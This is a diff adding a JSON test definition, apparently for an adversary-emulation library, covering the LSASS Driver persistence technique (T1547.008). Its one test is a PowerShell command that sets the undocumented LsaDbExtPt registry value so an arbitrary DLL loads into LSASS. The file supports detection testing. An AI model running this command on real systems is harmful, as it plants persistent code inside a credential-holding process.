@@ -1,0 +1,13 @@
+{
+  "ID": "T1547.008",
+  "Title": "Boot or Logon Autostart Execution: LSASS Driver",
+  "Description": "This technique covers abusing LSASS-related autostart mechanisms, such as undocumented registry keys, to load an arbitrary DLL into the LSASS process so that it executes automatically with elevated privileges on boot or logon.",
+  "atomic_tests": [
+    {
+      "title": "Modify Registry to load Arbitrary DLL into LSASS - LsaDbExtPt",
+      "auto_generated_guid": "8ecef16d-d289-46b4-917b-0dba6dc81cf1",
+      "description": "Modifies an undocumented registry key to configure an arbitrary DLL to be loaded into LSASS.",
+      "command": "New-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NTDS -Name LsaDbExtPt -Value \"#{dll_path}\"\n"
+    }
+  ]
+}
